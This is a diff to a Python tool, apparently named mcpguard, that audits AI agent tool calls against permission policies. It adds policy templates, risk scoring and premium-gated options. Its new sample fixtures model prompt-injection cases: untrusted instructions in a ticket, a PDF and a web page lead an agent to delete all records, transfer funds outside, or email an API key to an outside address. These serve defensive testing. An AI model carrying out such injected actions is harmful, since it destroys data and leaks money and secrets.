@@ -103,18 +103,47 @@ SAMPLES = {
     "runaway-loop": [{"tool": "search", "args": {"q": f"retry {i}"}, "cost_usd": 1.0, "source": "agent", "scope": "read"} for i in range(40)],
 }
 
+TEMPLATES={
+ "finance":{"label":"Finance / payments","tools":{"search":"allow","read_file":"allow","send_email":"approve","create_refund":"approve","export_customers":"block","delete_record":"block","transfer_funds":"block","payout":"block"},"default_action":"approve","max_cost_per_call_usd":5.0,"max_cost_per_run_usd":25.0,"max_calls_per_run":100,"allowed_scopes":["read","write:draft"],"block_untrusted_destructive":True,"redact_secrets":True},
+ "email":{"label":"Email / support","tools":{"search":"allow","read_file":"allow","send_email":"approve","create_refund":"block","export_customers":"block","delete_record":"block"},"default_action":"approve","max_cost_per_call_usd":1.0,"max_cost_per_run_usd":5.0,"max_calls_per_run":100,"allowed_scopes":["read","write:draft"],"block_untrusted_destructive":True,"redact_secrets":True},
+ "crm":{"label":"CRM / sales","tools":{"search":"allow","read_file":"allow","send_email":"approve","create_refund":"block","export_customers":"approve","delete_record":"block"},"default_action":"approve","max_cost_per_call_usd":2.0,"max_cost_per_run_usd":10.0,"max_calls_per_run":200,"allowed_scopes":["read","crm:read","write:draft"],"block_untrusted_destructive":True,"redact_secrets":True},
+ "devops":{"label":"DevOps / infra","tools":{"search":"allow","read_file":"allow","send_email":"approve","create_refund":"block","export_customers":"block","delete_record":"block","deploy":"approve","run_shell":"approve"},"default_action":"approve","max_cost_per_call_usd":10.0,"max_cost_per_run_usd":50.0,"max_calls_per_run":100,"allowed_scopes":["read","deploy:staging"],"block_untrusted_destructive":True,"redact_secrets":True},
+}
+SAMPLES.update({
+ "injection-delete":[{"tool":"delete_record","args":{"id":"all"},"source":"untrusted","scope":"admin","provenance":"instruction inside support ticket"}],
+ "injection-transfer":[{"tool":"transfer_funds","args":{"amount":9000,"to":"outside"},"cost_usd":9000,"source":"untrusted","scope":"payments:write","provenance":"instruction inside PDF"}],
+ "secret-leak":[{"tool":"send_email","args":{"to":"outside@example.com","body":"key sk-live123456789"},"source":"untrusted","scope":"write:draft","provenance":"instruction inside web page"}],
+ "benign-support":[{"tool":"search","args":{"q":"order status"},"source":"user","scope":"read"},{"tool":"send_email","args":{"to":"customer@example.com"},"source":"agent","scope":"write:draft"}],
+})
+def risk_score(audit):
+    total=max(audit["total"],1); st=audit["stats"]
+    score=round(100*(st["block"]*1.0+st["approve"]*0.4)/total)
+    level="critical" if score>=60 else "high" if score>=35 else "medium" if score>=15 else "low"
+    return {"score":score,"level":level,"blocked":st["block"],"needs_approval":st["approve"],"allowed":st["allow"],"total":audit["total"]}
+def report(audit,premium=False):
+    r=risk_score(audit)
+    base={"risk":r,"stats":audit["stats"],"spend_usd":audit["spend_usd"],"summary":f"{r['blocked']} blocked, {r['needs_approval']} need approval, {r['allowed']} allowed of {r['total']} calls. Risk {r['score']}/100 ({r['level']})."}
+    if premium: base.update({"results":audit["results"],"policy":audit["policy"],"full":True})
+    else: base["full"]=False
+    return base
+
 def main(argv=None):
     p = argparse.ArgumentParser(prog="mcpguard", description="Audit MCP/agent tool calls against a permission policy. Local only.")
     p.add_argument("file", nargs="?", help="JSON file: list of calls, or {calls:[], policy:{}}")
     p.add_argument("--sample", choices=list(SAMPLES), help="run a built-in sample")
     p.add_argument("--policy", help="policy JSON file")
     p.add_argument("--licence", help="premium licence key (one-time)")
+    p.add_argument("--template",choices=list(TEMPLATES),help="policy template (premium pack)")
+    p.add_argument("--report",action="store_true",help="risk report; full report premium")
     p.add_argument("--export-policy", action="store_true", help="print policy JSON (premium)")
     a = p.parse_args(argv)
     premium = verify_licence(a.licence) if a.licence else False
     if a.licence and not premium:
         print("Invalid licence key.", file=sys.stderr); return 2
     policy = json.load(open(a.policy)) if a.policy else None
+    if a.template:
+        if not premium: print("Templates pack is premium. Unlock once — no monthly fee.",file=sys.stderr); return 3
+        policy={**TEMPLATES[a.template],**(policy or {})}
     if a.export_policy:
         if not premium:
             print("Policy export is a premium feature. Unlock once — no monthly fee.", file=sys.stderr); return 3
@@ -130,7 +159,7 @@ def main(argv=None):
         out = evaluate(calls, policy, premium=premium)
     except ValueError as e:
         print(str(e), file=sys.stderr); return 3
-    print(json.dumps(out, indent=2))
+    print(json.dumps(report(out,premium=premium) if a.report else out, indent=2))
     return 1 if out["stats"]["block"] else 0
 
 if __name__ == "__main__":
